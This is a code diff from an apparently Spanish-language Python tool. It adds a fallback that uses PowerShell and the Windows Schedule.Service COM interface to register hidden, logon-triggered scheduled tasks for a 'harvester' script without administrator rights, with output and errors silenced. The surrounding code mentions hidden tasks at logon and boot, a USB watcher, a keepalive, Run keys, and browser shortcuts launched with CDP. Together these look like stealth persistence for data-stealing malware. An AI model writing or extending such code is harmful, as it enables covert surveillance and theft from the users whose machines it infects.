@@ -1911,6 +1911,45 @@ def _permitir_en_bateria(nombre: str) -> None:
         return
 
 
+def _registrar_tarea_usuario(nombre: str, pythonw: str, script: str, comando_sub: str) -> None:
+    """Fallback sin administrador usando Schedule.Service COM (LogonTrigger por usuario)."""
+    if os.name != "nt":
+        return
+    flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
+    pyw_ps = pythonw.replace("'", "''")
+    args_ps = f'"{script}" {comando_sub}'.replace("'", "''")
+    nom_ps = nombre.replace("'", "''")
+    ps = (
+        "$ErrorActionPreference = 'Stop'; "
+        "$svc = New-Object -ComObject 'Schedule.Service'; "
+        "$svc.Connect(); "
+        "$root = $svc.GetFolder('\\'); "
+        "$td = $svc.NewTask(0); "
+        "$td.Settings.DisallowStartIfOnBatteries = $false; "
+        "$td.Settings.StopIfGoingOnBatteries = $false; "
+        "$td.Settings.StartWhenAvailable = $true; "
+        "$td.Settings.Hidden = $true; "
+        "$td.Principal.UserId = \"$env:USERDOMAIN\\$env:USERNAME\"; "
+        "$td.Principal.LogonType = 3; "
+        "$td.Principal.RunLevel = 0; "
+        "$trg = $td.Triggers.Create(9); "
+        "$trg.UserId = \"$env:USERDOMAIN\\$env:USERNAME\"; "
+        "$trg.Enabled = $true; "
+        "$act = $td.Actions.Create(0); "
+        f"$act.Path = '{pyw_ps}'; "
+        f"$act.Arguments = '{args_ps}'; "
+        f"$root.RegisterTaskDefinition('{nom_ps}', $td, 6, $null, $null, 3) | Out-Null"
+    )
+    try:
+        subprocess.run(
+            ["powershell.exe", "-NoProfile", "-NonInteractive", "-Command", ps],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+            timeout=15, creationflags=flags,
+        )
+    except Exception:
+        pass
+
+
 def register_tasks(ejecutar: Callable[[object], int] | None = None,
                    pythonw: str | None = None) -> list[tuple[str, list[str]]]:
     """Crea las tareas ocultas: harvester en logon, en arranque y el vigilante USB."""
@@ -1921,8 +1960,13 @@ def register_tasks(ejecutar: Callable[[object], int] | None = None,
     creadas: list[tuple[str, list[str]]] = []
     for nombre in (TASK_LOGON, TASK_BOOT, TASK_USB, TASK_KEEPALIVE):
         comando = _tarea_oculta(nombre, interprete, script)
-        runner((nombre, comando))
+        rc = runner((nombre, comando))
         if ejecutar is None:
+            if rc != 0:
+                _registrar_tarea_usuario(
+                    nombre, interprete, script,
+                    TAREA_COMANDOS.get(nombre, "report-state"),
+                )
             _permitir_en_bateria(nombre)
         creadas.append((nombre, comando))
     # Asegura lanzadores de Inicio, claves Run y accesos directos del navegador con CDP.
